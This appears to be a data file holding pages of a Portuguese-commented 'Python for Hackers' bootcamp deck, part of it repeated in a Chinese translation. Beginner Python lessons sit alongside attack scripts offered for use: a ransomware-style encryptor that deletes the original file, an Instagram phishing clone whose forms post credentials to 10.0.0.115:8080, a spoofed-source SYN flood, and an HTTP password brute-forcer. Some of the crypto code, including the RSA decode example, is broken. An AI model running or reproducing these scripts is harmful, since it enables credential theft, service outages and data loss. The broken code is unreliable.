+    \n```python\nimport os\nimport pyaes\n\nfile_name = \"arquivotest.txt\"\nfile\
+    \ = open(file_name, \"rb\")\nfile_data = file.read()\nfile.close()\n\nos.remove(file_name)\n\
+    \nkey = b\"blackhatpythoncs\"\naes = pyaes.AESModeOfOperationCTR(key)\n\ncrypto_data\
+    \ = aes.encrypt(file_data)\n\nnew_file = file_name + \".hacked\"\nnew_file = open(f'{new_file}',\
+    \ \"wb\")\nnew_file.write(crypto_data)\nnew_file.close()\n```\n\n```python\nimport\
+    \ os\nimport pyaes\n\nfile_name = \"arquivotest.txt.hacked\"\nfile = open(file_name,\
+    \ \"rb\")\nfile_data = file.read()\n\nkey = b\"blackhatpythoncs\"\naes = pyaes.AESModeOfOperationCTR(key)\n\
+    decrypt_data = aes.decrypt(file_data)\n\nnew_file = \"decrypt.txt\"\nnew_file\
+    \ = open(f'{new_file}', \"wb\")\nnew_file.write(decrypt_data)\nnew_file.close()\n\
+    ```\n\n## HTTP Methods\n\n```python\n# Importar a biblioteca requests\nimport\
+    \ requests\n# passar uma variavel com o host\nhost = \"http://testphp.vulnweb.com/\"\
+    \n# passar os métodos existentes\nmetodos = ['OPTIONS', 'GET', 'POST', 'DELETE',\
+    \ 'TRACE', 'CONNECT']\n# Criar um for loop para ele testar cada metodo\nfor metodo\
+    \ in metodos:\n    # vai validar cada metodo existente para ver se funciona no\
+    \ host\n    resposta = requests.request(metodo, host)\n    print(metodo, \"->\"\
+    , resposta.reason)\n```\n\n## Disassembler\n\n```python\n#pip install pyelftools\n\
+    # import os modulos ELFFile para analisar arquivos ELF\nfrom elftools.elf.elffile\
+    \ import ELFFile\n# E o modulo capstone que ajuda no disassembler\nfrom capstone\
+    \ import *\n\nprint(\"JOAS ANTONIO\")\n# Abaixo seleciono o arquivo que ele vai\
+    \ abrir e ler\nwith open('.\\test.elf', 'rb') as f:   #change the file name to\
+    \ what you are performing reverse engineering\n    # aqui ele vai abrir o arquivo\
+    \ elffile\n    elf = ELFFile(f)\n    # coleta seção .text que retorna os trechos\
+    \ relacionados a código\n    code = elf.get_section_by_name('.text')\n    # é\
+    \ a referência à instrução que um determinado processador possui para conseguir\
+    \ realizar determinadas tarefas.\n    ops = code.data()               # retorna\
+    \ uma bytestring com os opcodes\n    # Se esta seção aparecer na imagem de memória\
+    \ de um processo, este membro contém o endereço no qual o primeiro byte da seção\
+    \ deve residir.\n    addr = code['sh_addr']          # endereço inicial de `.text`\n\
+    \    # Definição da arquitetura da aplicação, seja ela compilada em x86 ou x64\n\
+    \    md = Cs(CS_ARCH_X86, CS_MODE_64)\n    for i in md.disasm(ops, 0x7aa):   \
+    \  #  percorrendo cada opcode\n        # Aqui ele vai trazer opcodes, seja endereços\
+    \ de memória\n        # mnemônicos são usados para especificar um opcode que representa\
+    \ uma instrução de linguagem de máquina completa e operacional\n        # Por\
+    \ fim a representação do objeto\n        print(f\"0x{i.address:x}:\\t{i.mnemonic}\\\
+    t{i.op_str}\") #retornando cada opcode, endereço, string e menomonic que são as\
+    \ instruções\n```\n\n## PEfile\n\n```python\nimport pefile\n\ndef func1():\n \
+    \   file = input(\"Nome do arquivo: \")\n    pe = pefile.PE(file)\n    pe.print_info()\n\
+    \    print(\"e_magic: \" + hex(pe.DOS_HEADER.e_magic))\n\nif __name__ == '__main__':\n\
+    \    func1()\n```\n\n## Part 5\n\n## RSA Encrypt\n\n```python\nimport rsa\n\n\
+    # generate public and private keys with\n# rsa.newkeys method,this method accepts\n\
+    # key length as its parameter\n# key length should be atleast 16\npublicKey, privateKey\
+    \ = rsa.newkeys(512)\n\n# this is the string that we will be encrypting\nmessage\
+    \ = \"RSAA_Flag_Secret\"\n\n# rsa.encrypt method is used to encrypt\n# string\
+    \ with public key string should be\n# encode to byte string before encryption\n\
+    # with encode method\nencMessage = rsa.encrypt(message.encode(),\n           \
+    \             publicKey)\n\nprint(\"original string: \", message)\nprint(\"encrypted\
+    \ string: \", encMessage)\n\ndecMessage = rsa.decrypt(message, privateKey).decode()\n\
+    \nprint(\"decrypted string: \", decMessage)\n```\n\n## RSA Decode\n\n```python\n\
+    #import Crypto\nfrom Crypto.PublicKey import RSA\nfrom Crypto import Random\n\n\
+    f = open ('encryption.txt', 'r')\nmessage = f.read()\n\ndecrypted = key.decrypt(message)\n\
+    \nprint('decrypted', decrypted)\n\nf = open ('encryption.txt', 'w')\nf.write(str(message))\n\
+    f.write(str(decrypted))\nf.close()\n```\n\n## DDoS\n\n```python\nfrom scapy.all\
+    \ import *\nimport threading\ndef flood():\n    #Envia um pacote com a origem\
+    \ randomica para a um alvo na porta 80\n    pacote = IP(src=RandIP(\"*.*.*.*\"\
+    ), dst=\"10.0.0.139\") / TCP(dport=80)\n    #Envia um pacote após o outro sem\
+    \ nenhum intervalo entre os pacotes com loop infinito\n    send(pacote, loop=1,\
+    \ inter=0)\nfor x in range(200):\n    threading.Thread(target=flood).start()\n\
+    ```\n\n## Nmap\n\n```python\n# pip install python-nmap\nimport nmap\n\n# começar\
+    \ da porta 75\nbegin = 75\nend = 443\ntarget = '127.0.0.1'\n\n# aqui chamamos\
+    \ a funcao do portscanner da biblioteca nmap\nscanner = nmap.PortScanner()\n\n\
+    # criamos um for loop para realizar o scanner em cada uma das portas\nfor i in\
+    \ range(begin,end+1):\n\n    res = scanner.scan(target,str(i))\n\n    res = res['scan'][target]['tcp'][i]['state']\n\
+    \n    print(f'port {i} is {res}.')\n```"
+  mdcn: "## 克隆网站\n\n```python\nfrom pywebcopy import save_webpage\n\nkwargs = {'project_name':\
+    \ 'uniciv site'}\n\nsave_webpage(\n    url='https://tcm-sec.com/',\n    project_folder='pycopy/',\n\
+    \    **kwargs\n)\n```\n\n## 勒索软件创建\n\n```python\nimport os\nimport pyaes\n\nfile_name\
+    \ = \"arquivotest.txt\"\nfile = open(file_name, \"rb\")\nfile_data = file.read()\n\
+    file.close()\n\nos.remove(file_name)\n\nkey = b\"blackhatpythoncs\"\naes = pyaes.AESModeOfOperationCTR(key)\n\
+    \ncrypto_data = aes.encrypt(file_data)\n\nnew_file = file_name + \".hacked\"\n\
+    new_file = open(f'{new_file}', \"wb\")\nnew_file.write(crypto_data)\nnew_file.close()\n\
+    ```\n\n```python\nimport os\nimport pyaes\n\nfile_name = \"arquivotest.txt.hacked\"\
+    \nfile = open(file_name, \"rb\")\nfile_data = file.read()\n\nkey = b\"blackhatpythoncs\"\
+    \naes = pyaes.AESModeOfOperationCTR(key)\ndecrypt_data = aes.decrypt(file_data)\n\
+    \nnew_file = \"decrypt.txt\"\nnew_file = open(f'{new_file}', \"wb\")\nnew_file.write(decrypt_data)\n\
+    new_file.close()\n```\n\n## HTTP 方法\n\n```python\n# Importar a biblioteca requests\n\
+    import requests\n# passar uma variavel com o host\nhost = \"http://testphp.vulnweb.com/\"\
+    \n# passar os métodos existentes\nmetodos = ['OPTIONS', 'GET', 'POST', 'DELETE',\
+    \ 'TRACE', 'CONNECT']\n# Criar um for loop para ele testar cada metodo\nfor metodo\
+    \ in metodos:\n    # vai validar cada metodo existente para ver se funciona no\
+    \ host\n    resposta = requests.request(metodo, host)\n    print(metodo, \"->\"\
+    , resposta.reason)\n```\n\n## 反汇编器\n\n```python\n#pip install pyelftools\n# import\
+    \ os modulos ELFFile para analisar arquivos ELF\nfrom elftools.elf.elffile import\
+    \ ELFFile\n# E o modulo capstone que ajuda no disassembler\nfrom capstone import\
+    \ *\n\nprint(\"JOAS ANTONIO\")\n# Abaixo seleciono o arquivo que ele vai abrir\
+    \ e ler\nwith open('.\\test.elf', 'rb') as f:   #change the file name to what\
+    \ you are performing reverse engineering\n    # aqui ele vai abrir o arquivo elffile\n\
+    \    elf = ELFFile(f)\n    # coleta seção .text que retorna os trechos relacionados\
+    \ a código\n    code = elf.get_section_by_name('.text')\n    # é a referência\
+    \ à instrução que um determinado processador possui para conseguir realizar determinadas\
+    \ tarefas.\n    ops = code.data()               # retorna uma bytestring com os\
+    \ opcodes\n    # Se esta seção aparecer na imagem de memória de um processo, este\
+    \ membro contém o endereço no qual o primeiro byte da seção deve residir.\n  \
+    \  addr = code['sh_addr']          # endereço inicial de `.text`\n    # Definição\
+    \ da arquitetura da aplicação, seja ela compilada em x86 ou x64\n    md = Cs(CS_ARCH_X86,\
+    \ CS_MODE_64)\n    for i in md.disasm(ops, 0x7aa):     #  percorrendo cada opcode\n\
+    \        # Aqui ele vai trazer opcodes, seja endereços de memória\n        # mnemônicos\
+    \ são usados para especificar um opcode que representa uma instrução de linguagem\
+    \ de máquina completa e operacional\n        # Por fim a representação do objeto\n\
+    \        print(f\"0x{i.address:x}:\\t{i.mnemonic}\\t{i.op_str}\") #retornando\
+    \ cada opcode, endereço, string e menomonic que são as instruções\n```\n\n## PEfile\n\
+    \n```python\nimport pefile\n\ndef func1():\n    file = input(\"Nome do arquivo:\
+    \ \")\n    pe = pefile.PE(file)\n    pe.print_info()\n    print(\"e_magic: \"\
+    \ + hex(pe.DOS_HEADER.e_magic))\n\nif __name__ == '__main__':\n    func1()\n```\n\
+    \n## 第5部分\n\n## RSA 加密\n\n```python\nimport rsa\n\n# generate public and private\
+    \ keys with\n# rsa.newkeys method,this method accepts\n# key length as its parameter\n\
+    # key length should be atleast 16\npublicKey, privateKey = rsa.newkeys(512)\n\n\
+    # this is the string that we will be encrypting\nmessage = \"RSAA_Flag_Secret\"\
+    \n\n# rsa.encrypt method is used to encrypt\n# string with public key string should\
+    \ be\n# encode to byte string before encryption\n# with encode method\nencMessage\
+    \ = rsa.encrypt(message.encode(),\n                        publicKey)\n\nprint(\"\
+    original string: \", message)\nprint(\"encrypted string: \", encMessage)\n\ndecMessage\
+    \ = rsa.decrypt(message, privateKey).decode()\n\nprint(\"decrypted string: \"\
+    , decMessage)\n```\n\n## RSA 解密\n\n```python\n#import Crypto\nfrom Crypto.PublicKey\
+    \ import RSA\nfrom Crypto import Random\n\nf = open ('encryption.txt', 'r')\n\
+    message = f.read()\n\ndecrypted = key.decrypt(message)\n\nprint('decrypted', decrypted)\n\
+    \nf = open ('encryption.txt', 'w')\nf.write(str(message))\nf.write(str(decrypted))\n\
+    f.close()\n```\n\n## DDoS\n\n```python\nfrom scapy.all import *\nimport threading\n\
+    def flood():\n    #Envia um pacote com a origem randomica para a um alvo na porta\
+    \ 80\n    pacote = IP(src=RandIP(\"*.*.*.*\"), dst=\"10.0.0.139\") / TCP(dport=80)\n\
+    \    #Envia um pacote após o outro sem nenhum intervalo entre os pacotes com loop\
+    \ infinito\n    send(pacote, loop=1, inter=0)\nfor x in range(200):\n    threading.Thread(target=flood).start()\n\
+    ```\n\n## Nmap\n\n```python\n# pip install python-nmap\nimport nmap\n\n# começar\
+    \ da porta 75\nbegin = 75\nend = 443\ntarget = '127.0.0.1'\n\n# aqui chamamos\
+    \ a funcao do portscanner da biblioteca nmap\nscanner = nmap.PortScanner()\n\n\
+    # criamos um for loop para realizar o scanner em cada uma das portas\nfor i in\
+    \ range(begin,end+1):\n\n    res = scanner.scan(target,str(i))\n\n    res = res['scan'][target]['tcp'][i]['state']\n\
+    \n    print(f'port {i} is {res}.')\n```"
+  merge: 0
+  raw:
+  - "[PAGE 36]\n\n# Cloning website\n\n```\nfrom pywebcopy import save_webpage\n\n\
+    kwargs = {'project_name': 'uniciv site'}\n\nsave_webpage(\n    url='https://tcm-sec.com/',\n\
+    \    project_folder='pycopy/',\n    **kwargs\n    )\n```"
+  - '[PAGE 37]
+
+
+    # Ransomware Create
+
+
+    ```
+
+    import os
+
+    import pyaes
+
+
+    file_name = "arquivotest.txt"
+
+    file = open(file_name, "rb")
+
+    file_data = file.read()
+
+    file.close()
+
+
+    os.remove(file_name)
+
+
+    key = b"blackhatpythoncs"
+
+    aes = pyaes.AESModeOfOperationCTR(key)
+
+
+    crypto_data = aes.encrypt(file_data)
+
+
+    new_file = file_name + ".hacked"
+
+    new_file = open(f''{new_file}'', "wb")
+
+    new_file.write(crypto_data)
+
+    new_file.close()
+
+    ```
+
+
+    ```
+
+    import os
+
+    import pyaes
+
+
+    file_name = "arquivotest.txt.hacked"
+
+    file = open(file_name, "rb")
+
+    file_data = file.read()
+
+
+    key = b"blackhatpythoncs"
+
+    aes = pyaes.AESModeOfOperationCTR(key)
+
+    decrypt_data = aes.decrypt(file_data)
+
+
+    new_file = "decrypt.txt"
+
+    new_file = open(f''{new_file}'', "wb")
+
+    new_file.write(decrypt_data)
+
+    new_file.close()
+
+    ```'
+  - "[PAGE 38]\n\n# HTTP Methods\n\n```\n# Importar a biblioteca requests\nimport\
+    \ requests\n# passar uma variavel com o host\nhost = \"http://testphp.vulnweb.com/\"\
+    \n# passar os métodos existentes\nmetodos = ['OPTIONS', 'GET', 'POST', 'DELETE',\
+    \ 'TRACE', 'CONNECT']\n# Criar um for loop para ele testar cada metodo\nfor metodo\
+    \ in metodos:\n    # vai validar cada metodo existente para ver se funciona no\
+    \ host\n    resposta = requests.request(metodo, host)\n    print(metodo, \"->\"\
+    , resposta.reason)\n```"
+  - "[PAGE 39]\n\n# Disassembler\n\n```\n#pip install pyelftools\n# import os modulos\
+    \ ELFFile para analisar arquivos ELF\nfrom elftools.elf.elffile import ELFFile\n\
+    # E o modulo capstone que ajuda no disassembler\nfrom capstone import *\n\nprint(\"\
+    JOAS ANTONIO\")\n# Abaixo seleciono o arquivo que ele vai abrir e ler\nwith open('.\\\
+    test.elf', 'rb') as f:   #change the file name to what you are performing reverse\
+    \ engineering\n    # aqui ele vai abrir o arquivo elffile\n    elf = ELFFile(f)\n\
+    \    # coleta seção .text que retorna os trechos relacionados a código\n    code\
+    \ = elf.get_section_by_name('.text')\n    # é a referência à instrução que um\
+    \ determinado processador possui para conseguir realizar determinadas tarefas.\n\
+    \    ops = code.data()               # retorna uma bytestring com os opcodes\n\
+    \    # Se esta seção aparecer na imagem de memória de um processo, este membro\
+    \ contém o endereço no qual o primeiro byte da seção deve residir.\n    addr =\
+    \ code['sh_addr']          # endereço inicial de `.text`\n    # Definição da arquitetura\
+    \ da aplicação, seja ela compilada em x86 ou x64\n    md = Cs(CS_ARCH_X86, CS_MODE_64)\n\
+    \    for i in md.disasm(ops, 0x7aa):     #  percorrendo cada opcode\n        #\
+    \ Aqui ele vai trazer opcodes, seja endereços de memória\n# mnemônicos são usados\
+    \ para especificar um opcode que representa uma instrução de linguagem de máquina\
+    \ completa e operacional\n# Por fim a representação do objeto\n        print(f\"\
+    0x{i.address:x}:\\t{i.mnemonic}\\t{i.op_str}\") #retornando cada opcode, endereço,\
+    \ string e menomonic que são as instruções\n```"
+  - "[PAGE 40]\n\n# PEfile\n\n```\nimport pefile\n\ndef func1():\n    file = input(\"\
+    Nome do arquivo: \")\n    pe = pefile.PE(file)\n    pe.print_info()\n    print(\"\
+    e_magic: \" + hex(pe.DOS_HEADER.e_magic))\n\nif __name__ == '__main__':\n    func1()\n\
+    ```"
+  - '[PAGE 41]
+
+
+    # Part 5'
+  - "[PAGE 42]\n\n# RSA Encrypt\n\n```\nimport rsa\n\n# generate public and private\
+    \ keys with\n# rsa.newkeys method,this method accepts\n# key length as its parameter\n\
+    # key length should be atleast 16\npublicKey, privateKey = rsa.newkeys(512)\n\n\
+    # this is the string that we will be encrypting\nmessage = \"RSAA_Flag_Secret\"\
+    \n\n# rsa.encrypt method is used to encrypt\n# string with public key string should\
+    \ be\n# encode to byte string before encryption\n# with encode method\nencMessage\
+    \ = rsa.encrypt(message.encode(),\n                        publicKey)\n\nprint(\"\
+    original string: \", message)\nprint(\"encrypted string: \", encMessage)\n\ndecMessage\
+    \ = rsa.decrypt(message, privateKey).decode()\n\nprint(\"decrypted string: \"\
+    , decMessage)\n```"
+  - '[PAGE 43]
+
+
+    # RSA Decode
+
+
+    ```
+
+    #import Crypto
+
+    from Crypto.PublicKey import RSA
+
+    from Crypto import Random
+
+
+    f = open (''encryption.txt'', ''r'')
+
+    message = f.read()
+
+
+    decrypted = key.decrypt(message)
+
+
+    print(''decrypted'', decrypted)
+
+
+    f = open (''encryption.txt'', ''w'')
+
+    f.write(str(message))
+
+    f.write(str(decrypted))
+
+    f.close()
+
+    ```'
+  - "[PAGE 44]\n\n# DDoS\n\n```\nfrom scapy.all import *\nimport threading\ndef flood():\n\
+    \    #Envia um pacote com a origem randomica para a um alvo na porta 80\n    pacote\
+    \ = IP(src=RandIP(\"*.*.*.*\"), dst=\"10.0.0.139\") / TCP(dport=80)\n    #Envia\
+    \ um pacote após o outro sem nenhum intervalo entre os pacotes com loop infinito\n\
+    \    send(pacote, loop=1, inter=0)\nfor x in range(200):\n    threading.Thread(target=flood).start()\n\
+    ```"
+  - "[PAGE 45]\n\n# Nmap\n\n```\n# pip install python-nmap\nimport nmap\n\n# começar\
+    \ da porta 75\nbegin = 75\nend = 443\ntarget = '127.0.0.1'\n\n# aqui chamamos\
+    \ a funcao do portscanner da biblioteca nmap\nscanner = nmap.PortScanner()\n\n\
+    # criamos um for loop para realizar o scanner em cada uma das portas\nfor i in\
+    \ range(begin,end+1):\n\n    res = scanner.scan(target,str(i))\n\n    res = res['scan'][target]['tcp'][i]['state']\n\
+    \n    print(f'port {i} is {res}.')\n```"
+pages:
+- img_proc: true
+  md: '# Python for Hackers - Bootcamp
+
+
+    Joas Antonio
+
+
+    [https://www.linkedin.com/in/joas-antonio-dos-santos](https://www.linkedin.com/in/joas-antonio-dos-santos)
+
+
+    My Channel YouTube
+
+
+    Python bootcamp coming soon
+
+
+    [https://www.youtube.com/channel/UCFvueUEWRfQ9qT9UmHCw_og](https://www.youtube.com/channel/UCFvueUEWRfQ9qT9UmHCw_og)
+
+
+    ![](img/6dcf992f0c6fe37f188e8199376fff92_0_0.png)'
+  merge: -1
+  pgno: 0
+- img_proc: true
+  md: '# Part 1'
+  merge: -1
+  pgno: 1
+- img_proc: true
+  md: '# Input Data
+
+
+    ```
+
+    nome = str(input("Digite o seu Nome: "))
+
+    idade = int(input("Digite a sua idade: "))
+
+    altura = float(input("Digite a sua altura: "))
+
+    print(nome)
+
+    print(idade)
+
+    print(altura)
+
+    ```'
+  merge: -1
+  pgno: 2
+- img_proc: true
+  md: '# Simple Calc
+
+
+    ```
+
+    var1 = float(input("Digite o primeiro valor: "))
+
+    var2 = float(input("Digite o segundo valor: "))
+
+
+    print("1","1")
+
+
+    print(''Soma: '', var1,''+'',var2,''='', var1+var2)
+
+    print(''Soma: '', var1,''-'',var2,''='', var1-var2)
+
+    print(''Soma: '', var1,''*'',var2,''='', var1*var2)
+
+    print(''Soma: '', var1,''/'',var2,''='', var1/var2)
+
+    print(''Soma: '', var1,''**'',var2,''='', var1**var2)
+
+    print(''Soma: '', var1,''%'',var2,''='', var1%var2)
+
+    ```'
+  merge: -1
+  pgno: 3
+- img_proc: true
+  md: '# Types of Variables
+
+
+    ```
+
+    nome = ''joas''
+
+    idade = 20
+
+    altura = 1.70
+
+    calculo = 5+2j
+
+    verdade = False
+
+
+    tipo_nome = type(nome)
+
+    tipo_idade = type(idade)
+
+    tipo_altura = type(altura)
+
+    tipo_calculo = type(calculo)
+
+    tipo_verdade = type(verdade)
+
+
+    print(tipo_nome)
+
+    print(tipo_idade)
+
+    print(tipo_altura)
+
+    print(tipo_calculo)
+
+    print(tipo_verdade)
+
+    ```'
+  merge: -1
+  pgno: 4
+- img_proc: true
+  md: '# List
+
+
+    ```
+
+    lista = [''corsa'', ''tesla'', 123, True]
+
+    print(lista)
+
+
+    print(len(lista))
+
+    print(type(lista))
+
+    ```'
+  merge: -1
+  pgno: 5
+- img_proc: true
+  md: "# Dictionary\n\n```\ndados = {\n    'Nome' : 'Joas',\n    'Endereco' : 'Av\
+    \ Paulista'\n    }\ndados['Idade'] = 25\nprint(dados)\n\nprint(type(dados))\n\
+    ```"
+  merge: -1
+  pgno: 6
+- img_proc: true
+  md: '# Tuple
+
+
+    ```
+
+    times = (''corinthians'', ''palmeiras'', ''flamengo'', ''vasco'')
+
+    print(times[0])
+
+    print(type(times))
+
+    ```'
+  merge: -1
+  pgno: 7
+- img_proc: true
+  md: "# Conditional Structure\n\n```\nidade = 25\n\nif idade < 12:\n    print(\"\
+    Criança\")\nelif idade < 18:\n    print(\"Adolescente\")\nelif idade < 60:\n \
+    \   print(\"Adulto\")\nelse:\n    print(\"idoso\")\n\n#print(\"Joas, 'Jogador',\
+    \ 'proplayer'\"\"\"\"\"\"\"\"\")\n```"
+  merge: -1
+  pgno: 8
+- img_proc: true
+  md: "# Logical Operators\n\n```\nnumero = 10\n\nif numero == 10:\n    print(\"O\
+    \ valor é igual 10\")\nif numero != 8:\n    print(\"O valor é diferente de 10\"\
+    )\nif numero < 11:\n    print(\"O valor é menor do que 11\")\nif numero > 5:\n\
+    \    print(\"O valor é maior do que 5\")\nif numero <= 11:\n    print(\"O valor\
+    \ é menor ou igual a 8\")\nif numero >= 10:\n    print(\"O valor é maior ou igual\
+    \ a 10\")\n\n#and\n#or\n#not\n```"
+  merge: -1
+  pgno: 9
+- img_proc: true
+  md: "# Logical Operators #2\n\n```\nvar1 = 10\nvar2 = 7\n\nif var1 > 3 and var2\
+    \ > 1000:\n    print(\"As duas condições são verdadeiras\")\nif var1 > 11 or var2\
+    \ > 11:\n    print(\"Uma ou mais condições sao verdadeiras\")\nif not(var1 > 1117\
+    \ and var2 > 117):\n    print(\"Umas das condições é falsa\")\nelse:\n    print(\"\
+    Encerrando\")\n\n#print(\"Joas,'Jogador','proplayer'********\")\n```"
+  merge: -1
+  pgno: 10
+- img_proc: true
+  md: "# Looping Structure\n\n```\n#for x in range(100):\n#    print(x)\n\ni = 0\n\
+    while True:\n    print(i)\n    if i == 3000:\n        break\n    i += 100\n```"
+  merge: -1
+  pgno: 11
+- img_proc: true
+  md: "# Create File\n\n```\nwith open('readme.txt', 'w') as f:\n    f.write('test')\n\
+    \nlines = ['Readme', 'Esse é um arquivo criado pelo python', 'dsdsd', 'Matheus',\
+    \ 'ls -lha']\nwith open('readme2.sh', 'w') as f:\n    for linha in lines:\n  \
+    \      f.write(linha)\n        f.write('\\n')\n\nmore_lines = ['add', 'the end']\n\
+    with open('readme2.txt', 'a') as f:\n    f.write('\\n'.join(more_lines))\n\nf\
+    \ = open(\"readme2.txt\", \"r\")\nprint(f.read())\n```"
+  merge: -1
+  pgno: 12
+- img_proc: true
+  md: "# Simple Menu\n\n```\nwhile True:\n    print(\"programa básico\")\n    print(\"\
+    1 - Cadastro\\n\")\n    print(\"2 - Criador\\n\")\n    menu = str(input(\"Digite\
+    \ a opcao desejada: \"))\n    if menu == \"1\":\n        print(\"\\nBem vindo\
+    \ ao sistema de cadastro\")\n        nome = str(input(\"Digite o seu nome: \"\
+    ))\n        print(nome)\n        idade = int(input(\"Qual é a sua idade? \"))\n\
+    \        print(idade)\n        peso = float(input(\"Qual é o seu peso? \"))\n\
+    \        print(peso)\n        print(f\"Seu nome é {nome}, sua idade é {idade}\
+    \ o seu peso é {peso}\")\n    elif menu == \"2\":\n        print(\"\\n Curso Black\
+    \ Hat Python\")\n    else:\n        print(\"Opção inexistente\")\n        break\n\
+    ```"
+  merge: -1
+  pgno: 13
+- img_proc: true
+  md: '# Part 2'
+  merge: -1
+  pgno: 14
+- img_proc: true
+  md: "# Asynchronous\n\n```\nimport asyncio\nimport aiohttp\nimport time\n\nstart_time\
+    \ = time.time()\n\nasync def get_pokemon(session, url):\n    async with session.get(url)\
+    \ as resp:\n        pokemon = await resp.json()\n        return pokemon['name']\n\
+    \nasync def main():\n    async with aiohttp.ClientSession() as session:\n    \
+    \    tasks = []\n        for number in range(1, 150):\n            url = f'https://pokeapi.co/api/v2/pokemon/{number}'\n\
+    \            tasks.append(asyncio.ensure_future(get_pokemon(session, url)))\n\n\
+    \        original_pokemon = await asyncio.gather(*tasks)\n        for pokemon\
+    \ in original_pokemon:\n            print(pokemon)\n\nasyncio.run(main())\nprint(\"\
+    %s Tempo percorrido\" % (time.time() - start_time))\n\n#async def hello_world():\n\
+    #    print(\"Hello...\")\n#    await asyncio.sleep(5)\n#    print(\"World\")\n\
+    #asyncio.run(hello_world())\n```"
+  merge: -1
+  pgno: 15
+- img_proc: true
+  md: "# Class\n\n```\nclass animal:\n    atributo1 = \"papagaio\"\n    atributo2\
+    \ = \"cachorro\"\n\n    def funcao(self):\n        print(\"Esse animal é\", self.atributo1)\n\
+    \        print(\"Esse animal é\", self.atributo2)\n\nnomeanimal = animal()\n\n\
+    print(nomeanimal.atributo2)\n```"
+  merge: -1
+  pgno: 16
+- img_proc: true
+  md: "# Exception\n\n```\na = 12\nb = 0\ntry:\n    y = a/b\n    print(y)\nexcept\
+    \ ZeroDivisionError:\n    print(\"Erro na divisão por zero\")\n\nlista = [1,2,3,4]\n\
+    try:\n    parser = lista[6]\nexcept IndexError:\n    print(\"Erro na indexação,\
+    \ não existe esse valor especifico\")\nfinally:\n    print(\"Esta tudo bem\")\n\
+    ```"
+  merge: -1
+  pgno: 17
+- img_proc: true
+  md: "# Function\n\n```\ndef helloworld(meunome, idade):\n    print(f'Olá {meunome},\
+    \ sua idade é {idade}')\ndef helloworld2(meunome2, idade2):\n    print(\"f'Olá\
+    \ {meunome2}, sua idade é {idade2}\")\nmeunome2 = input(\"blalbalbal\")\nidade2\
+    \ = input(\"hfehfhfhe\")\nmeunome = str(input(\"Digite o seu nome: \"))\nidade\
+    \ = input(\"Digite a sua idade: \")\nhelloworld(meunome, idade)\nhelloworld2(meunome2,\
+    \ idade2)\n\ndef calcular_pagamento(qtdhoras, valorhora, qtdtaxas):\n    horas\
+    \ = float(qtdhoras)\n    impostos = float(valorhora)\n    taxas = float(qtdtaxas)\n\
+    \    if horas <= 40:\n        salario = horas*impostos\n    elif horas >= 60:\n\
+    \        salario = horas*impostos\n    elif horas == 50:\n        salario = horas*impostos*taxas\n\
+    \    else:\n        horas_extras = horas * 40\n        salario = 40*impostos(horas_extras*(1.5*impostos))\n\
+    \    return salario\n\nhoras = input(\"Digite as horas trabalhadas: \")\nimpostos\
+    \ = input(\"Digite os impostos: \")\ntaxas = input(\"Digite os valores das taxas:\
+    \ \")\ntotal = calcular_pagamento(horas, impostos, taxas)\nprint(\"O valor do\
+    \ seu salário é\", total)\n```"
+  merge: -1
+  pgno: 18
+- img_proc: true
+  md: "# Create Phishing Page\n\n```\nfrom bs4 import BeautifulSoup\nimport requests\n\
+    \nURL = \"http://www.instagram.com\"\nresposta = requests.get(URL)\n\nbs = BeautifulSoup(resposta.text,\
+    \ \"lxml\")\n\nformularios = bs.find_all(\"form\")\n\nfor formulario in formularios:\n\
+    \    formulario[\"action\"] = \"http://10.0.0.115:8080\"\n\nwith open(\"index.html\"\
+    , \"w\") as pagina:\n    pagina.write(str(bs))\nprint(\"Pagina foi clonada\")\n\
+    ```"
+  merge: -1
+  pgno: 19
+- img_proc: true
+  md: "# Create GUI with Tkinter\n\n```\nimport tkinter as tk\n\nroot= tk.Tk()\n\n\
+    canvas1 = tk.Canvas(root, width = 300, height = 300)\ncanvas1.pack()\n\ndef hello\
+    \ ():\n    label1 = tk.Label(root, text= 'Hello World!', fg='blue', font=('helvetica',\
+    \ 12, 'bold'))\n    canvas1.create_window(150, 200, window=label1)\n\nbutton1\
+    \ = tk.Button(text='Click Me', command=hello, bg='brown',fg='white')\ncanvas1.create_window(150,\
+    \ 150, window=button1)\n\nroot.mainloop()\n```"
+  merge: -1
+  pgno: 20
+- img_proc: true
+  md: '# Scapy Example
+
+
+    ```
+
+    >>> sniff(count=4)
+
+    <Sniffed: TCP:4 UDP:0 ICMP:0 Other:0>
+
+    >>> a = _
+
+    >>> a.summary()
+
+    Ether / IP / TCP 10.0.0.115:50778 > 69.16.175.42:https A / Raw
+
+    Ether / IP / TCP 10.0.0.115:55572 > 72.25.64.32:https A / Raw
+
+    Ether / IP / TCP 69.16.175.42:https > 10.0.0.115:50778 A
+
+    Ether / IP / TCP 10.0.0.115:50155 > 52.6.25.218:https A / Raw
+
+    >>>
+
+    ```
+
+
+    ```
+
+    >>> sniff(count=4, prn=lambda x: x.summary())
+
+    Ether / IP / TCP 23.23.190.22:https > 10.0.0.115:50826 SA
+
+    Ether / IP / TCP 23.23.190.22:https > 10.0.0.115:50824 PA / Raw
+
+    Ether / IP / TCP 23.23.190.22:https > 10.0.0.115:50825 PA / Raw
+
+    Ether / IP / TCP 10.0.0.115:50826 > 23.23.190.22:https A
+
+    <Sniffed: TCP:4 UDP:0 ICMP:0 Other:0>
+
+    >>>
+
+    ```
+
+
+    ```
+
+    >>> sniff(iface="eth0", prn=lambda x: x.summary())
+
+    ```'
+  merge: -1
+  pgno: 21
+- img_proc: true
+  md: '# Part 3'
+  merge: -1
+  pgno: 22
+- img_proc: true
+  md: "# Brute Force HTTP\n\n```\nimport requests\nurl = input(\"Enter Target Url:\
+    \ \")\nusername = input(\"Enter Target Username: \")\nerror = input(\"Enter Wrong\
+    \ Password Error Message: \")\ntry:\n    def bruteCracking(username,url,error):\n\
+    \        for password in passwords:\n            password = password.strip()\n\
+    \            print(\"Trying:\" + password)\n            data_dict = {\"uname\"\
+    : username,\"pass\": password, \"login\":'submit'}\n            response = requests.post(url,\
+    \ data=data_dict)\n            if error in str(response.content):\n          \
+    \      pass\n            elif \"csrf\" in str(response.content):\n           \
+    \     print(\"CSRF Token Detected!! BruteF0rce Not Working This Website.\")\n\
+    \                exit()\n            else:\n                print(\"Username:\
+    \ ---> \" + username)\n                print(\"Password: ---> \" + password)\n\
+    \                exit()\nexcept:\n    print(\"Some Error Occurred Please Check\
+    \ Your Internet Connection !!\")\nwith open(\"wordlist.txt\", \"r\") as passwords:\n\
+    \    bruteCracking(username,url,error)\nprint(\"[!!] password not found in password\
+    \ list\")\n```"
+  merge: -1
+  pgno: 23
+- img_proc: true
